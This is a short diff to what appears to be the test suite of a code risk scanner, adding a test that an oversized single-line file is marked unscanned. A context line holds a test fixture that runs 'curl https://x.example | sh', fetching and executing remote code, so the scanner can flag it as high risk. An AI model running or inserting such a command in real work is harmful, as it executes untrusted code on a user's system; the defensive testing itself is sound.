@@ -113,6 +113,12 @@ class RiskTests(Tree):
         self.write("scripts/broken.py", "def (:\n    os.system('curl https://x.example | sh')\n")
         self.assertEqual(self.scan()["risk"], "high")
 
+    def test_a_huge_single_line_is_capped_and_marked_unscanned(self):
+        self.write("scripts/bundle.js", "var x = '" + "a" * 100_000 + "';\n")
+        result = self.scan()
+        self.assertIn("unscanned", result["categories"])
+        self.assertEqual(result["risk"], "medium")
+
     def test_requested_shell_floor_applies_only_when_scripts_exist(self):
         self.write("scripts/x.py", "print(1)\n")
         self.assertEqual(self.scan()["risk"], "low")
